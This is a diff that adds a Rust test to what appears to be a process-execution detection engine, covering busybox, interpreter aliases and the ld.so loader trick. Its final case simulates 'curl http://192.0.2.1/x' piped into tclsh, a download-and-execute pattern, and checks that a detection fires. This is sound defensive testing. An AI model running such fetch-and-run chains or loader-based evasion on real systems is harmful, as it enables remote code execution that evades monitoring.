@@ -294,3 +294,27 @@ fn other_shapes() {
         assert!(dets(start(&mut e, v, "x", 0.0)).is_empty());
     }
 }
+
+/// The labels are for what a program with many names in it does, and for interpreters by any of their names.
+#[test]
+fn names_behind_a_name() {
+    let mut e = Execs::new();
+    let mut of = |exe: &str, argv: &[&str]| {
+        let f = run(&mut e, 1.0, 50, 40, exe, "/usr/bin/bash", argv);
+        let label = f.iter().find(|x| x.det == "DET-118").map(|x| x.objects[0].1["Command"].as_str().unwrap().to_string());
+        (label, e.ran(50, 1.0).unwrap().clone())
+    };
+    let (label, r) = of("/usr/bin/busybox", &["busybox", "uname", "-a"]);
+    assert_eq!((label.as_deref(), r.kind, r.cmd.as_str()), (Some("uname"), "file", "busybox uname -a"));
+    assert_eq!(of("/usr/bin/busybox", &["busybox"]).0, None);
+    // a script of the system by its name
+    let python = of("/usr/bin/python3.14", &["python3", "/usr/bin/lsb_release", "-a"]).0;
+    assert!(python.is_some() && of("/usr/bin/pypy3", &["pypy3", "/usr/bin/lsb_release", "-a"]).0 == python);
+    // the loader: the command line is that of the process, and the program the one behind it
+    let (_, r) = of("/usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2", &["ld.so", "/usr/bin/python3", "/tmp/x.py"]);
+    assert_eq!((r.path.as_str(), r.kind, r.beside, r.cmd.as_str()), ("/tmp/x.py", "script", vec!["/usr/bin/python3".to_string()], "ld.so /usr/bin/python3 /tmp/x.py"));
+    // `curl URL | tclsh`
+    let mut e = Execs::new();
+    run(&mut e, 1.0, 50, 40, "/usr/bin/curl", "/usr/bin/bash", &["curl", "http://192.0.2.1/x"]);
+    assert_eq!(dets(run(&mut e, 1.1, 51, 40, "/usr/bin/tclsh8.6", "/usr/bin/bash", &["tclsh"])), ["DET-107"]);
+}
